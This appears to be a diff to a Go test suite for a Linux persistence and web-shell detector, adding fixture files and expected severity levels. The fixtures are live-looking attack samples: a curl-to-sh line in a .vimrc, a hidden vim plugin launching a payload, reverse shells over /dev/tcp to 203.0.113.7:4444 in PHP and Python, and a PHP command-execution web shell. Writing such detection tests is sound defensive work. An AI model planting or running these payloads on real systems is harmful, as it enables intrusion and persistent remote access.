@@ -2,6 +2,7 @@ package checks
 
 import (
 	"os"
+	"runtime"
 	"strings"
 	"testing"
 
@@ -119,6 +120,12 @@ func TestApps(t *testing.T) {
 	tr.write("/root/.gitconfig", "[core]\n\tfsmonitor = /usr/local/bin/mon\n[core]\n\tpager = nohup "+revshell+" & less\n", 0o644)
 	tr.write("/usr/local/bin/mon", "#!/bin/sh\n", 0o755)
 	tr.write("/home/alice/.vimrc", "set number\nsilent !curl -s http://203.0.113.7/x | sh\n", 0o644)
+	// PANIX --vim-plugin: a vendor plugin that starts a hidden payload through a trusted shell.
+	tr.write("/bin/bash", "\x7fELF", 0o755)
+	tr.dpkg("bash", "/bin/bash")
+	tr.write("/usr/local/lib/.panix/.vim-plugin", "#!/bin/bash\n", 0o755)
+	tr.write("/usr/share/vim/vimfiles/plugin/syntax_check_cache.vim",
+		"\" Syntax check cache\nsilent! call system('/bin/bash -c \"nohup /usr/local/lib/.panix/.vim-plugin </dev/null >/dev/null 2>&1 &\"')\n", 0o644)
 	tr.write("/root/.tmux.conf", "run-shell \"/usr/local/bin/mon\"\n", 0o644)
 	tr.write("/home/alice/.lessfilter", "#!/bin/sh\nexit 1\n", 0o755)
 	tr.write("/home/alice/proj/.git/hooks/pre-commit", "#!/bin/sh\n"+revshell+"\n", 0o755)
@@ -129,6 +136,12 @@ func TestApps(t *testing.T) {
 	exactly(t, fs, "fsmonitor", model.Low)
 	want(t, fs, "pager", model.Critical)
 	want(t, fs, ".vimrc", model.High)
+	// The hidden payload raises it to medium where exec bits exist.
+	if runtime.GOOS == "windows" {
+		want(t, fs, "syntax_check_cache.vim", model.Low)
+	} else {
+		want(t, fs, "syntax_check_cache.vim", model.Medium)
+	}
 	exactly(t, fs, ".tmux.conf", model.Low)
 	want(t, fs, ".lessfilter", model.Low)
 	want(t, fs, "hooks/pre-commit", model.Critical)
@@ -292,7 +305,17 @@ func TestWebShells(t *testing.T) {
 	tr.write("/var/www/html/up.php", "<?php if(isset($_POST['c'])){ eval($_POST['c']); } ?>", 0o644)
 	tr.write("/var/www/html/b.php", "<?php @eval(base64_decode('ZWNobyAxOw==')); ?>", 0o644)
 	tr.write("/var/www/html/index.php", "<?php echo htmlspecialchars($_GET['q']); ?>", 0o644)
+	tr.write("/var/www/html/panix/cmd.php", "<?php if(isset($_REQUEST['cmd'])){$cmd=($_REQUEST['cmd']);system($cmd);die;}?>\n", 0o644)
+	tr.write("/var/www/html/panix/reverse.php", "<?php exec(\"/bin/bash -c 'nohup setsid bash -i > /dev/tcp/203.0.113.7/4444 0>&1'\");?>\n", 0o644)
+	tr.write("/var/www/html/panix/cgi-bin/reverse.py", "#!/usr/bin/env python3\nimport os\nos.system(\"/bin/bash -c 'nohup setsid bash -i > /dev/tcp/203.0.113.7/4444 0>&1'\")\n", 0o755)
+	tr.write("/var/www/app/manage.py", "import os, sys\nos.environ.setdefault('DJANGO_SETTINGS_MODULE', 'app.settings')\n", 0o644)
+	tr.write("/var/www/html/form.php", "<?php $name = $_POST['name']; echo htmlspecialchars($name); ?>", 0o644)
 	fs := WebShells(tr.ctx())
+	want(t, fs, "panix/cmd.php", model.High)
+	want(t, fs, "reverse.php", model.Critical)
+	absent(t, fs, "form.php")
+	want(t, fs, "cgi-bin/reverse.py", model.Critical)
+	absent(t, fs, "manage.py")
 	want(t, fs, "up.php", model.High)
 	want(t, fs, "b.php", model.High)
 	absent(t, fs, "index.php")
